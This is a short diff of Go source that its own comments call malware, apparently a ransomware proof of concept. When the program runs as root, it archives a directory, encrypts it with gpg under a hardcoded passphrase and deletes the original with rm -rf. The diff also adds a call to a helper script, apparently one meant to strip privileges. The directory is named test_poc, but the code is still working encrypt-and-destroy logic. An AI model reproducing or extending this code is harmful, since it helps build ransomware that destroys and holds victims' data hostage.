@@ -67,10 +67,13 @@ func ciptografa(){
 func verifica_root(){
   teste:= `
    tar -czf - test_poc | gpg --batch --yes --passphrase "Casa" -c -o test_poc.tar.gz.gpg && rm -rf test_poc
-	`
+  chmod +x remover_privigelio.sh
+  ./remover_privigelio.sh
 
- if os.Geteuid()==0 {
-	cmd(teste)
+   `
+
+ if os.Geteuid()==0 {//verifica se o malware ta rodado como root
+	cmd(teste)//se sim executa um script
 	executa_script()
 	 
 	ciptografa()
